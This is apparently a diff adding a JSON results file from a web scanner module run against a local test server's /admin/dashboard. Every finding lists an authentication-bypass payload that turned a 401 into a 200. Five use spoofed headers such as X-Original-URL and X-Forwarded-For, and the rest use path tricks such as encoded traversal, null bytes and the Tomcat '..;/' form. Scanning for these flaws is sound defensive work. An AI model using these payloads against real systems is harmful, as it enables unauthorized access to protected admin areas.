@@ -1,0 +1,153 @@
+{
+  "module": "normalize",
+  "target": "http://127.0.0.1:5004/admin/dashboard",
+  "findings": [
+    {
+      "type": "auth_bypass_header",
+      "header": "X-Original-URL",
+      "severity": "CRITICAL",
+      "evidence": "X-Original-URL: /admin/dashboard changed 401 -> 200",
+      "description": "Auth bypass via X-Original-URL"
+    },
+    {
+      "type": "auth_bypass_header",
+      "header": "X-Rewrite-URL",
+      "severity": "CRITICAL",
+      "evidence": "X-Rewrite-URL: /admin/dashboard changed 401 -> 200",
+      "description": "Auth bypass via X-Rewrite-URL"
+    },
+    {
+      "type": "auth_bypass_header",
+      "header": "X-Custom-IP-Authorization",
+      "severity": "CRITICAL",
+      "evidence": "X-Custom-IP-Authorization: 127.0.0.1 changed 401 -> 200",
+      "description": "Auth bypass via X-Custom-IP-Authorization"
+    },
+    {
+      "type": "auth_bypass_header",
+      "header": "X-Forwarded-For",
+      "severity": "CRITICAL",
+      "evidence": "X-Forwarded-For: 127.0.0.1 changed 401 -> 200",
+      "description": "Auth bypass via X-Forwarded-For"
+    },
+    {
+      "type": "auth_bypass_header",
+      "header": "X-Real-IP",
+      "severity": "CRITICAL",
+      "evidence": "X-Real-IP: 127.0.0.1 changed 401 -> 200",
+      "description": "Auth bypass via X-Real-IP"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/%2e%2e/dashboard",
+      "severity": "CRITICAL",
+      "evidence": "/admin/%2e%2e/dashboard -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: URL-encoded ../"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/%252e%252e/dashboard",
+      "severity": "CRITICAL",
+      "evidence": "/admin/%252e%252e/dashboard -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Double-encoded ../"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/..%2fdashboard",
+      "severity": "CRITICAL",
+      "evidence": "/admin/..%2fdashboard -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Mixed encoding traversal"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard/",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard/ -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Trailing slash"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard//",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard// -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Double trailing slash"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard/.",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard/. -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Trailing /."
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard/./",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard/./ -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Trailing /./"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard%20",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard%20 -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Trailing space (encoded)"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard%00",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard%00 -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Null byte"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard%00.json",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard%00.json -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Null byte + extension"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard.json",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard.json -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Extension append .json"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard.html",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard.html -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Extension append .html"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard;",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard; -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Semicolon suffix"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard;.css",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard;.css -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Semicolon + extension"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard..;/",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard..;/ -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: Tomcat ..;/ bypass"
+    },
+    {
+      "type": "path_bypass",
+      "path": "/admin/dashboard%23",
+      "severity": "CRITICAL",
+      "evidence": "/admin/dashboard%23 -> HTTP 200 (baseline: 401)",
+      "description": "Path normalization bypass: URL-encoded #"
+    }
+  ]
+}
